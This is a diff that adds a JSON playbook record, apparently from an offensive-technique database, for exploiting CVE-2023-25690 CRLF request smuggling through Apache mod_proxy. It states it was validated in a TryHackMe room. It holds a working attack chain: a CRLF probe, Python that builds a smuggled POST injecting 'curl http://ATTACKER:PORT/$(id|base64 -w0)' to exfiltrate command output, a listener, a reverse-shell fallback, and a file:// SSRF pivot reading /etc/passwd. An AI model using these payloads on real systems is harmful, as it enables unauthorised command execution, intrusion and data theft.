@@ -1,0 +1,408 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "apache-modproxy-rewrite-crlf-smuggling",
+  "technique_id": "TECH-BE7F241F66C17E61",
+  "name": "Apache mod_proxy RewriteRule CRLF request smuggling (CVE-2023-25690)",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "request_smuggling",
+  "platform": "Apache HTTP Server 2.4.0-2.4.55 frontend using RewriteRule with [P] to proxy a path prefix into a backend query parameter",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Apache httpd 2.4.55",
+    "mod_rewrite",
+    "mod_proxy",
+    "PHP"
+  ],
+  "description": "A RewriteRule such as RewriteRule \"^/page/(.*)\" \"http://backend:8080/index.php?page=$1\" [P] appends the captured path to the backend request target. Apache 2.4.0 through 2.4.55 fail to reject encoded CR/LF in the captured value (CVE-2023-25690), so an attacker can inject CRLF and make the backend parse a second, fully controlled request. This reaches backend-only routes and upgrades a GET-only readfile/LFI into a POST to an internal command-injection endpoint.",
+  "concept": "Smuggle an arbitrary request to an internal backend through an Apache mod_proxy RewriteRule.",
+  "objective": "Smuggle an arbitrary request to an internal backend through an Apache mod_proxy RewriteRule.",
+  "prerequisites": [],
+  "indicators": [
+    "Frontend and backend expose different Server headers or app behavior for the same URL.",
+    "The proxied path prefix is rewritten into a backend query parameter (for example /page/x becomes backend/index.php?page=x).",
+    "Frontend is Apache 2.4.0-2.4.55 and uses RewriteRule with the [P] proxy flag.",
+    "Appending %20HTTP/1.1%0d%0aX-Probe:%20yes to a proxied path still returns 200."
+  ],
+  "flag_method": {
+    "method": "Read the internal endpoint output or execute a command that prints the target flag.",
+    "location": "Backend application, container filesystem, or a host reachable through the container pivot.",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Content-Length belongs to the decoded body that the backend receives, not to the URL-encoded outer path.",
+    "The backend responds to the first rewritten request; the smuggled response may never return to the client, so exfiltrate out of band.",
+    "Leave / and : literal in the path when encoded slashes are disabled; encode CR/LF, spaces, and pipe.",
+    "A trailing dummy GET absorbs the ' HTTP/1.1' and headers Apache appends to the captured value.",
+    "In application/x-www-form-urlencoded bodies, an ampersand splits PHP POST fields; avoid it or double-encode it so the backend receives %26."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "public",
+    "url": "https://github.com/dhmosfunk/CVE-2023-25690-POC",
+    "author": "dhmosfunk; validated against TryHackMe Contrabando writeups",
+    "retrieved_at": "2026-12-03",
+    "source_urls": [
+      "https://github.com/dhmosfunk/CVE-2023-25690-POC"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/dhmosfunk/CVE-2023-25690-POC"
+  ],
+  "source_repository": "public",
+  "author": "dhmosfunk; validated against TryHackMe Contrabando writeups",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated on a TryHackMe Apache 2.4.55 frontend/2.4.54 backend during the Contrabando room. A smuggled POST reached the backend gen.php command-injection sink and base64 id output arrived at the attacker listener.",
+    "evidence": "Frontend path accepted %0d%0a; backend returned Server: Apache/2.4.54 (Debian); listener logged /<base64 of uid=33(www-data)>.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-03T06:30:01.152337+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated on a TryHackMe Apache 2.4.55 frontend/2.4.54 backend during the Contrabando room. A smuggled POST reached the backend gen.php command-injection sink and base64 id output arrived at the attacker listener. Frontend path accepted %0d%0a; backend returned Server: Apache/2.4.54 (Debian); listener logged /<base64 of uid=33(www-data)>.",
+  "when": {
+    "signals": [
+      "proxy path prefix mapped into a query parameter",
+      "different Apache versions on frontend and backend",
+      "internal-only endpoint that requires POST",
+      "LFI/readfile can only issue GET requests",
+      "CVE-2023-25690"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "detect-crlf",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm CRLF injection in the proxied path",
+      "action": "Compare root and proxied-path response headers, then append an encoded CRLF probe to the proxied path. A 200 response from the backend (often with a different Server header) confirms the captured value reaches the backend request line unsanitized.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -D - 'http://TARGET/page/probe%20HTTP/1.1%0d%0aX-Probe:%20yes' -o /dev/null",
+      "commands": [
+        {
+          "shell": "curl -sS -D - 'http://TARGET/page/probe%20HTTP/1.1%0d%0aX-Probe:%20yes' -o /dev/null",
+          "description": "",
+          "expected": "Backend response, typically Server: Apache/2.4.54 (Debian) or the internal app's headers."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Backend response, typically Server: Apache/2.4.54 (Debian) or the internal app's headers.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try %0D%0A case variants and a dummy header; if encoded slashes are rejected, keep / literal and encode only spaces, CR/LF, and pipe.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "map-rewrite",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Derive the backend target from the rewrite",
+      "action": "Fuzz or read the frontend/backend source to learn how /prefix/x is rewritten. Confirm the backend base URL and that the captured x is appended as a query value. If a readfile/LFI exists, use it to fetch the backend index and application source.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/page/index.php' ; curl -sS 'http://TARGET/page/gen.php'",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/page/index.php' ; curl -sS 'http://TARGET/page/gen.php'",
+          "description": "",
+          "expected": "PHP source or backend error showing /var/www/html/index.php and the page parameter."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "PHP source or backend error showing /var/www/html/index.php and the page parameter.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Probe common backend ports (8080) and read /proc/self/cmdline or Apache config through the LFI.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-smuggled-post",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Build the smuggled POST request",
+      "action": "Compose the captured value as: a dummy request line, blank line, the POST to the backend-only endpoint, its headers and body, then a blank line and a dummy GET. URL-encode CR/LF as %0D%0A, spaces as %20, and pipe as %7C. Content-Length must equal the decoded body that reaches the backend, not the outer URL length.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "body = 'length=;curl http://ATTACKER:PORT/$(id|base64 -w0);'\npost = ('POST /gen.php HTTP/1.1\\r\\nHost: localhost\\r\\n'\n        'Content-Type: application/x-www-form-urlencoded\\r\\n'\n        f'Content-Length: {len(body)}\\r\\n\\r\\n{body}')\npayload = 'probe HTTP/1.1\\r\\nHost: localhost\\r\\n\\r\\n' + post + '\\r\\n\\r\\nGET /probe2'\npath = '/page/' + payload.replace('\\r','%0D').replace('\\n','%0A').replace(' ','%20').replace('|','%7C')",
+      "language": "python",
+      "tool": "",
+      "expected": "The backend executes the smuggled POST while the frontend proxies the rewritten GET.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Send the raw request with a socket instead of a normalizing client; verify the double-CRLF boundaries and Content-Length.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exfiltrate",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Exfiltrate command output out of band",
+      "action": "The frontend usually returns only the response to the first rewritten request, so the smuggled response can be lost. Make the injected command send its output to a listener (curl with base64 in the path) or spawn a reverse shell.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -m http.server 8000",
+      "commands": [
+        {
+          "shell": "python3 -m http.server 8000",
+          "description": "",
+          "expected": "Listener log shows GET /<base64> containing id or flag output from the target."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Listener log shows GET /<base64> containing id or flag output from the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a reverse shell payload; if the target cannot reach the listener, write output to a web-accessible path and read it via the LFI.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "pivot",
+      "order": 5,
+      "phase": "post_exploitation",
+      "title": "Pivot from the backend container",
+      "action": "From the command-injection shell, enumerate the container network. Reach host-only services, use file:// SSRF to read host source, and feed attacker-controlled content into template rendering or other dangerous sinks.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "hostname -I ; curl -s -d 'website_url=file:///etc/passwd' http://172.18.0.1:5000/",
+      "commands": [
+        {
+          "shell": "hostname -I ; curl -s -d 'website_url=file:///etc/passwd' http://172.18.0.1:5000/",
+          "description": "",
+          "expected": "Host service reachable from the container and file contents reflected in the response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Host service reachable from the container and file contents reflected in the response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /proc/self/net/route, /etc/hosts, and /proc/self/cmdline to locate internal services.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "detect-crlf",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm CRLF injection in the proxied path",
+      "action": "Compare root and proxied-path response headers, then append an encoded CRLF probe to the proxied path. A 200 response from the backend (often with a different Server header) confirms the captured value reaches the backend request line unsanitized.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS -D - 'http://TARGET/page/probe%20HTTP/1.1%0d%0aX-Probe:%20yes' -o /dev/null",
+      "commands": [
+        {
+          "shell": "curl -sS -D - 'http://TARGET/page/probe%20HTTP/1.1%0d%0aX-Probe:%20yes' -o /dev/null",
+          "description": "",
+          "expected": "Backend response, typically Server: Apache/2.4.54 (Debian) or the internal app's headers."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Backend response, typically Server: Apache/2.4.54 (Debian) or the internal app's headers.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try %0D%0A case variants and a dummy header; if encoded slashes are rejected, keep / literal and encode only spaces, CR/LF, and pipe.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "map-rewrite",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Derive the backend target from the rewrite",
+      "action": "Fuzz or read the frontend/backend source to learn how /prefix/x is rewritten. Confirm the backend base URL and that the captured x is appended as a query value. If a readfile/LFI exists, use it to fetch the backend index and application source.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'http://TARGET/page/index.php' ; curl -sS 'http://TARGET/page/gen.php'",
+      "commands": [
+        {
+          "shell": "curl -sS 'http://TARGET/page/index.php' ; curl -sS 'http://TARGET/page/gen.php'",
+          "description": "",
+          "expected": "PHP source or backend error showing /var/www/html/index.php and the page parameter."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "PHP source or backend error showing /var/www/html/index.php and the page parameter.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Probe common backend ports (8080) and read /proc/self/cmdline or Apache config through the LFI.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-smuggled-post",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Build the smuggled POST request",
+      "action": "Compose the captured value as: a dummy request line, blank line, the POST to the backend-only endpoint, its headers and body, then a blank line and a dummy GET. URL-encode CR/LF as %0D%0A, spaces as %20, and pipe as %7C. Content-Length must equal the decoded body that reaches the backend, not the outer URL length.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "body = 'length=;curl http://ATTACKER:PORT/$(id|base64 -w0);'\npost = ('POST /gen.php HTTP/1.1\\r\\nHost: localhost\\r\\n'\n        'Content-Type: application/x-www-form-urlencoded\\r\\n'\n        f'Content-Length: {len(body)}\\r\\n\\r\\n{body}')\npayload = 'probe HTTP/1.1\\r\\nHost: localhost\\r\\n\\r\\n' + post + '\\r\\n\\r\\nGET /probe2'\npath = '/page/' + payload.replace('\\r','%0D').replace('\\n','%0A').replace(' ','%20').replace('|','%7C')",
+      "language": "python",
+      "tool": "",
+      "expected": "The backend executes the smuggled POST while the frontend proxies the rewritten GET.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Send the raw request with a socket instead of a normalizing client; verify the double-CRLF boundaries and Content-Length.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exfiltrate",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Exfiltrate command output out of band",
+      "action": "The frontend usually returns only the response to the first rewritten request, so the smuggled response can be lost. Make the injected command send its output to a listener (curl with base64 in the path) or spawn a reverse shell.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -m http.server 8000",
+      "commands": [
+        {
+          "shell": "python3 -m http.server 8000",
+          "description": "",
+          "expected": "Listener log shows GET /<base64> containing id or flag output from the target."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Listener log shows GET /<base64> containing id or flag output from the target.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a reverse shell payload; if the target cannot reach the listener, write output to a web-accessible path and read it via the LFI.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "pivot",
+      "order": 5,
+      "phase": "post_exploitation",
+      "title": "Pivot from the backend container",
+      "action": "From the command-injection shell, enumerate the container network. Reach host-only services, use file:// SSRF to read host source, and feed attacker-controlled content into template rendering or other dangerous sinks.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "hostname -I ; curl -s -d 'website_url=file:///etc/passwd' http://172.18.0.1:5000/",
+      "commands": [
+        {
+          "shell": "hostname -I ; curl -s -d 'website_url=file:///etc/passwd' http://172.18.0.1:5000/",
+          "description": "",
+          "expected": "Host service reachable from the container and file contents reflected in the response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Host service reachable from the container and file contents reflected in the response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /proc/self/net/route, /etc/hosts, and /proc/self/cmdline to locate internal services.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "Burp Suite"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-03T06:30:01.155043+00:00",
+  "updated_at": "2026-12-03T06:30:21.522056+00:00"
+}
